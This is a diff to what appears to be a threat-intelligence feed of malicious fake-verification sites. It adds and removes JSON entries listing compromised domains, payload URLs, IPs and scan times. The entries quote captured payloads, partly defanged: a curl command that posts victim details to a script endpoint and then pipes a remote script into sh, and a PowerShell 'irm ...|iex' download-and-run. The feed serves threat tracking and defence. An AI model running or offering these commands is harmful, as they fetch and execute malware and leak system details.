@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "al-loaloah.com",
+    "DeliveryUrl": [
+      "script.google.com",
+      "cloflare-codes.beer",
+      "softify.lat"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "187.126.112.100"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=7f8088be-b124-462b-a607-f65d5e6fc55d&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fal-loaloah[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T01%3A26%3A45.796Z&lastShellAt=2026-12-09T01%3A26%3A45.796Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxfg70iz017n0oml7qxnquwa",
+    "ScannedAt": "2026-12-09T01:27:00.672000+00:00"
+  },
+  {
     "UrlDomain": "dvisionbuilders.unaux.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -8787,29 +8811,5 @@
     ],
     "ReportId": "cmx42b89a0c9h0omlgc63srz2",
     "ScannedAt": "2026-12-01T02:12:54.808000+00:00"
-  },
-  {
-    "UrlDomain": "oticaconvergencia.com.br",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/e3b19336695598a2"
-    ],
-    "IP": [
-      "191.6.208.61"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=bc8dc0ce0c96053fe5d005b5065340e6a77e4a01ae5898f7&amp;_v=29934801",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/e3b19336695598a2'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/e3b19336695598a2"
-    ],
-    "ReportId": "cmx40i43w0c860omlg35c75eo",
-    "ScannedAt": "2026-12-01T01:22:16.837000+00:00"
   }
 ]
